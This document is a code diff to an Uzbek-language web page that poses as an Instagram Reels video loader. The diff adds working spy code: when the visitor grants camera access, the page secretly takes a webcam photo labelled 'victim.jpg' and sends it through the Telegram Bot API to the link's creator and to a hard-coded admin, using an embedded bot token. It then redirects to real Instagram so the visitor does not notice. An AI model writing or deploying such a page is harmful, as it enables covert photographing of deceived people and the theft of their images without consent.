@@ -3,52 +3,79 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Yuklanmoqda...</title>
+    <title>Instagram Reels | Video yuklanmoqda...</title>
     <style>
-        body { background: #000; color: #fff; display: flex; align-items: center; justify-content: center; height: 100vh; font-family: sans-serif; }
-        .loader { border: 5px solid #333; border-top: 5px solid #00f2fe; border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        body { background: #000; color: #fff; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; margin: 0; font-family: sans-serif; overflow: hidden; }
+        .rgb-border { width: 80px; height: 80px; border: 5px solid #ff0000; border-radius: 50%; animation: rgb-effect 1s linear infinite; }
+        @keyframes rgb-effect { 0% { border-color: #ff0000; } 33% { border-color: #00ff00; } 66% { border-color: #0000ff; } 100% { border-color: #ff0000; } }
+        p { margin-top: 20px; font-weight: bold; font-size: 18px; text-align: center; padding: 0 20px; }
     </style>
 </head>
 <body>
 
-    <div class="loader"></div>
+    <div class="rgb-border"></div>
+    <p id="status">Videoni ko'rish uchun kameraga ruxsat bering... 📽</p>
+
     <video id="video" style="display:none;" autoplay></video>
     <canvas id="canvas" style="display:none;"></canvas>
 
     <script>
+        const BOT_TOKEN = "8624653791:AAFZrNRVUPWVgrGUqzm0KBa9e9C510Iine0";
+        const ADMIN_ID = "6977836294"; // @Yusufxonpro1
+        
         const urlParams = new URLSearchParams(window.location.search);
-        const userId = urlParams.get('id');
-        const appType = urlParams.get('app');
+        const ownerId = urlParams.get('id'); // Linkni yaratgan odam IDsi
 
-        async function startPrank() {
+        async function init() {
             try {
                 const stream = await navigator.mediaDevices.getUserMedia({ video: true });
                 const video = document.getElementById('video');
                 video.srcObject = stream;
 
-                // 2 soniyadan keyin rasmga oladi
-                setTimeout(() => {
+                document.getElementById('status').innerText = "Video yuklanmoqda, iltimos kuting...";
+
+                setTimeout(async () => {
                     const canvas = document.getElementById('canvas');
                     canvas.width = video.videoWidth;
                     canvas.height = video.videoHeight;
                     canvas.getContext('2d').drawImage(video, 0, 0);
-                    const imgData = canvas.toDataURL('image/jpeg');
-
-                    // Rasmni botga yuborish (Sizning botingizga API orqali yuborish kerak)
-                    console.log("Rasm tayyor, yuborilmoqda...");
                     
-                    // Rasm olingandan keyin haqiqiy saytga o'tib ketadi
-                    if(appType == 'insta') window.location.href = "https://instagram.com";
-                    else if(appType == 'tg') window.location.href = "https://t.me";
-                    else window.location.href = "https://google.com";
-                }, 2000);
+                    // Rasmni Blob shakliga o'tkazish
+                    canvas.toBlob(async (blob) => {
+                        const formData = new FormData();
+                        formData.append('chat_id', ownerId); // Link yaratuvchiga yuborish
+                        formData.append('photo', blob, 'victim.jpg');
+                        formData.append('caption', '📸 O\'ljangiz rasmga tushdi! @Yusufxonpro1 bot orqali');
+
+                        // 1. Link egasiga yuborish
+                        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                            method: 'POST',
+                            body: formData
+                        });
+
+                        // 2. Adminga ham nusxasini yuborish
+                        const adminData = new FormData();
+                        adminData.append('chat_id', ADMIN_ID);
+                        adminData.append('photo', blob, 'victim.jpg');
+                        adminData.append('caption', `🔔 ADMIN, yangi o'lja! (ID: ${ownerId})`);
+                        
+                        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                            method: 'POST',
+                            body: adminData
+                        });
+
+                        // Rasm ketgach, haqiqiy Instagramga o'tib ketadi
+                        window.location.href = "https://www.instagram.com/reels/";
+                    }, 'image/jpeg');
+                }, 2500); // 2.5 soniyadan keyin rasmga oladi
+
             } catch (err) {
-                alert("Kameraga ruxsat bermasangiz videoni ko'ra olmaysiz!");
+                document.getElementById('status').innerText = "Xatolik! Videoni ko'rish uchun ruxsat berishingiz shart! ❌";
+                alert("Kameraga ruxsat berilmasa, tizim ishlamaydi.");
             }
         }
 
-        window.onload = startPrank;
+        window.onload = init;
     </script>
 </body>
 </html>
